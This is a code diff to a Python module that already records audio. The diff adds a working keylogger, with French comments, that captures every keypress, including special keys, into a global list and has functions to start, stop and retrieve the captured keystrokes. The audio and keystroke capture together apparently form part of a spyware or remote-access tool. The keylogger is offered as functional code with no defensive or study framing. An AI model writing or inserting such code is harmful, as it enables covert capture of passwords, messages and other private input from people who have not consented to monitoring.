@@ -81,3 +81,48 @@ def record_audio(seconds: int, sample_rate: int = 44100) -> bytes:
         wf.setframerate(sample_rate)
         wf.writeframes(recording.tobytes())
     return buffer.getvalue()
+
+ #fonction keylogger
+touches: list[str] = []
+listener = None
+
+def enregistrer_touche(key) -> None:
+    """Ajoute chaque touche pressée dans la liste."""
+    try:
+        if key.char is not None:
+            touches.append(key.char)
+    except AttributeError:
+        if key == keyboard.Key.space:
+            touches.append(" ")
+        elif key == keyboard.Key.enter:
+            touches.append("\n")
+        else:
+            touches.append(f"[{key.name}]")
+
+def start_keylogger() -> str:
+    """Démarre le keylogger."""
+    global listener
+    if listener is not None:
+        return "Le keylogger est déjà actif."
+    listener = keyboard.Listener(on_press=enregistrer_touche)
+    listener.start()
+    return "Keylogger démarré."
+
+
+def stop_keylogger() -> str:
+    """Arrête le keylogger."""
+    global listener
+    if listener is None:
+        return "Le keylogger n'est pas actif."
+    listener.stop()
+    listener = None
+    return "Keylogger arrêté."
+
+
+def get_keylogs() -> str:
+    """Récupère les touches enregistrées et vide la liste."""
+    if not touches:
+        return "Aucune frappe enregistrée."
+    contenu = "".join(touches)
+    touches.clear()
+    return contenu
